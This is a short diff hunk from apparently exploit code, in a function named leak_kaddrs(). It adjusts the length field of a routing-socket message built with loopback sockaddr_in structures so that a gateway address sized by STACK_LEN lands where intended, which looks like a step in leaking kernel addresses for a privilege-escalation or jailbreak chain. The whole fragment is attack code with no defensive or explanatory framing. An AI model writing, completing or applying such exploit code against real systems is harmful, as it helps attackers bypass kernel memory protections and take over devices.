@@ -348,7 +348,9 @@ function leak_kaddrs() {
   dst_addr.sin_len = sockaddr_in.sizeof;
   dst_addr.sin_family = AF_INET;
   dst_addr.sin_addr = 0x0100007f; // 127.0.0.1
-	
+
+  msg.rtm.rtm_msglen += sockaddr_in.sizeof;
+
   const gateway_addr = sockaddr_in.new(msg.addr.add(msg.rtm.rtm_msglen));
   gateway_addr.sin_len = STACK_LEN;
   gateway_addr.sin_family = AF_INET;
